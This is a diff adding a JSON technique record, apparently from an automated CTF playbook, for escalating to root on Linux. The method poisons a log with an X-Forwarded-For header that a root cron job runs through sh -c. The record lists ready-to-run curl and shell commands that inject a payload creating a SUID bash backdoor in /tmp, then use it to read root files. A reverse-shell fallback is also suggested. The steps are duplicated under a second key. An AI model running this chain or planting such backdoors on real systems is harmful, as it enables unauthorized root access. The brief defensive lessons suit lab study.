@@ -1,0 +1,355 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-log-poisoning-root-cron-sh-injection",
+  "technique_id": "TECH-998E9F6A73804E5A",
+  "name": "Log poisoning into a root cron sh -c command injection",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "privilege_escalation",
+  "platform": "Linux web servers with root cron log processing",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Linux",
+    "cron",
+    "PHP",
+    "shell",
+    "X-Forwarded-For"
+  ],
+  "description": "A root cron job reads a web-writable log and passes each line to sh -c (for example, echo $ip >> /root/logged). If an application logs an attacker-controlled header such as X-Forwarded-For without validation, injecting shell metacharacters into that header results in root command execution the next time the cron runs.",
+  "concept": "Escalate from a local web user to root by poisoning a log file that a privileged cron executes.",
+  "objective": "Escalate from a local web user to root by poisoning a log file that a privileged cron executes.",
+  "prerequisites": [],
+  "indicators": [
+    "root cron script reads /var/www/.../logged",
+    "sh -c \"echo $line ...\"",
+    "X-Forwarded-For logged by a local dev app",
+    "world-writable log file"
+  ],
+  "flag_method": {
+    "method": "Poison the log with shell metacharacters and let the root cron execute them.",
+    "location": "/root after SUID bash",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Log files processed by privileged shells are an execution surface, not just data.",
+    "X-Forwarded-For is attacker-controlled and must never be trusted in shell commands.",
+    "A localhost-only dev app can still be the pivot when it writes to a root-processed log."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Kitty: the X-Forwarded-For payload was written to /var/www/development/logged, the root cron executed it, /tmp/bckdr became SUID root, and /tmp/bckdr -p read /root/root.txt.",
+    "evidence": "SUID root bash and root flag read via the log-injection chain. No live flag or password is stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T19:25:29.941618+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Kitty: the X-Forwarded-For payload was written to /var/www/development/logged, the root cron executed it, /tmp/bckdr became SUID root, and /tmp/bckdr -p read /root/root.txt. SUID root bash and root flag read via the log-injection chain. No live flag or password is stored here.",
+  "when": {
+    "signals": [
+      "internal dev web app on 127.0.0.1",
+      "root cron reads a log file",
+      "log entries are executed by sh"
+    ],
+    "services": [
+      "http",
+      "ssh"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the internal app and the root log processor",
+      "action": "List listening ports and inspect /opt for cron scripts; read the script and the app source.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ss -lntp; ls -la /opt; cat /opt/log_checker.sh; cat /var/www/development/index.php",
+      "commands": [
+        {
+          "shell": "ss -lntp; ls -la /opt; cat /opt/log_checker.sh; cat /var/www/development/index.php",
+          "description": "",
+          "expected": "A localhost-only app and a root script such as: while read ip; do /usr/bin/sh -c \"echo $ip >> /root/logged\"; done < /var/www/development/logged"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A localhost-only app and a root script such as: while read ip; do /usr/bin/sh -c \"echo $ip >> /root/logged\"; done < /var/www/development/logged",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use pspy64 to watch root cron activity and find the touched files.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Confirm what gets logged and how to trigger it",
+      "action": "The dev app logs X-Forwarded-For when a blacklist SQLi pattern matches. Send a benign trigger and read the log.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: test' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'; cat /var/www/development/logged",
+      "commands": [
+        {
+          "shell": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: test' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'; cat /var/www/development/logged",
+          "description": "",
+          "expected": "The header value appears as a new line in the log file."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The header value appears as a new line in the log file.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check other headers/parameters the app writes to disk.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "inject",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Inject a SUID-bash payload through the logged header",
+      "action": "Send the command in X-Forwarded-For so the root cron's sh -c executes it; copy bash and set SUID.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: ;cp /bin/bash /tmp/bckdr && chmod 4755 /tmp/bckdr;' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: ;cp /bin/bash /tmp/bckdr && chmod 4755 /tmp/bckdr;' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'",
+          "description": "",
+          "expected": "The payload line is written to the log."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The payload line is written to the log.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a reverse shell or chmod +s /bin/bash instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "wait",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Wait for the root cron and use the SUID shell",
+      "action": "Poll for the SUID binary, then run it with -p to preserve euid 0.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for i in $(seq 1 120); do [ -u /tmp/bckdr ] && break; sleep 1; done; ls -l /tmp/bckdr; /tmp/bckdr -p -c 'id; cat /root/root.txt'",
+      "commands": [
+        {
+          "shell": "for i in $(seq 1 120); do [ -u /tmp/bckdr ] && break; sleep 1; done; ls -l /tmp/bckdr; /tmp/bckdr -p -c 'id; cat /root/root.txt'",
+          "description": "",
+          "expected": "euid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "euid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the log is cleared before the cron reads it, time the injection just before the minute.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the internal app and the root log processor",
+      "action": "List listening ports and inspect /opt for cron scripts; read the script and the app source.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ss -lntp; ls -la /opt; cat /opt/log_checker.sh; cat /var/www/development/index.php",
+      "commands": [
+        {
+          "shell": "ss -lntp; ls -la /opt; cat /opt/log_checker.sh; cat /var/www/development/index.php",
+          "description": "",
+          "expected": "A localhost-only app and a root script such as: while read ip; do /usr/bin/sh -c \"echo $ip >> /root/logged\"; done < /var/www/development/logged"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A localhost-only app and a root script such as: while read ip; do /usr/bin/sh -c \"echo $ip >> /root/logged\"; done < /var/www/development/logged",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use pspy64 to watch root cron activity and find the touched files.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Confirm what gets logged and how to trigger it",
+      "action": "The dev app logs X-Forwarded-For when a blacklist SQLi pattern matches. Send a benign trigger and read the log.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: test' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'; cat /var/www/development/logged",
+      "commands": [
+        {
+          "shell": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: test' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'; cat /var/www/development/logged",
+          "description": "",
+          "expected": "The header value appears as a new line in the log file."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The header value appears as a new line in the log file.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check other headers/parameters the app writes to disk.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "inject",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Inject a SUID-bash payload through the logged header",
+      "action": "Send the command in X-Forwarded-For so the root cron's sh -c executes it; copy bash and set SUID.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: ;cp /bin/bash /tmp/bckdr && chmod 4755 /tmp/bckdr;' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST http://127.0.0.1:8080/ -H 'X-Forwarded-For: ;cp /bin/bash /tmp/bckdr && chmod 4755 /tmp/bckdr;' --data 'username=x%27%20or%201%3D1--%20-' --data 'password=x'",
+          "description": "",
+          "expected": "The payload line is written to the log."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The payload line is written to the log.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a reverse shell or chmod +s /bin/bash instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "wait",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Wait for the root cron and use the SUID shell",
+      "action": "Poll for the SUID binary, then run it with -p to preserve euid 0.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for i in $(seq 1 120); do [ -u /tmp/bckdr ] && break; sleep 1; done; ls -l /tmp/bckdr; /tmp/bckdr -p -c 'id; cat /root/root.txt'",
+      "commands": [
+        {
+          "shell": "for i in $(seq 1 120); do [ -u /tmp/bckdr ] && break; sleep 1; done; ls -l /tmp/bckdr; /tmp/bckdr -p -c 'id; cat /root/root.txt'",
+          "description": "",
+          "expected": "euid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "euid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the log is cleared before the cron reads it, time the injection just before the minute.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "ss",
+    "curl",
+    "cat",
+    "pspy"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T19:25:29.942071+00:00",
+  "updated_at": "2026-12-02T19:25:29.968318+00:00"
+}
